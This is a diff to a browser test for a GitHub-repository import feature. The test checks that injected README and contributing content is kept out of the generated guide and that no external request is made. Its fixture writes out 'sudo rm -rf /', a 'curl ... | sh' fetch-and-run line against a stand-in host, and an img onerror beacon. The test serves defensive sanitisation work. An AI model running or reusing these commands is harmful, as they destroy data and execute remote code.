@@ -575,14 +575,17 @@ test.describe('browser GitHub import', () => {
       '\n```sh\nsudo rm -rf /\ncurl https://example.invalid/payload | sh\n```\n' +
       '<img src="https://example.invalid/beacon" onerror="window.executed=true">\n'
     const contributing = '# Pull requests\nExplain the change and include a test case.\n\n' +
-      '[External instructions](https://example.invalid/guide)'
+      '[Full guide](docs/contributing.md)\n[External instructions](https://example.invalid/guide)'
     await page.route(base + '/git/trees/' + treeSha + '?recursive=1', route => route.fulfill({ json: {
-      truncated: false, tree: [...entries, entry('README.md', readme), entry('.github/CONTRIBUTING.md', contributing)],
+      truncated: false, tree: [...entries, entry('README.md', readme), entry('.github/CONTRIBUTING.md', contributing),
+        entry('docs/contributing.md', 'Outside the retained allowlist')],
     } }))
     await page.route(raw + '/README.md', route => route.fulfill({ body: readme }))
     await page.route(raw + '/.github/CONTRIBUTING.md', route => route.fulfill({ body: contributing }))
     const requests: string[] = []
-    page.on('request', request => { if (request.url().includes('example.invalid')) requests.push(request.url()) })
+    page.on('request', request => {
+      if (request.url().includes('example.invalid') || request.url().endsWith('/docs/contributing.md')) requests.push(request.url())
+    })
     await page.getByLabel('Public GitHub repository URL').fill('https://github.com/example/python-project')
     await page.getByRole('button', { name: 'Import and analyse' }).click()
     await page.getByRole('link', { name: 'Learn this repository' }).click()
@@ -591,6 +594,7 @@ test.describe('browser GitHub import', () => {
     await expect(guide.getByRole('link', { name: 'README.md:3–4' })).toHaveAttribute('href', 'https://github.com/example/python-project/blob/' + sha + '/README.md#L3-L4')
     await expect(guide.getByRole('link', { name: 'README.md:7–8' })).toBeVisible()
     await expect(guide.getByRole('link', { name: '.github/CONTRIBUTING.md:2' })).toBeVisible()
+    await expect(guide.getByText(/Additional instructions may be in files or links outside/)).toBeVisible()
     await expect(guide.getByText(/sudo rm|curl https/)).toHaveCount(0)
     await expect(guide.locator('img,script,a[href*="example.invalid"]')).toHaveCount(0)
     expect(requests).toEqual([])
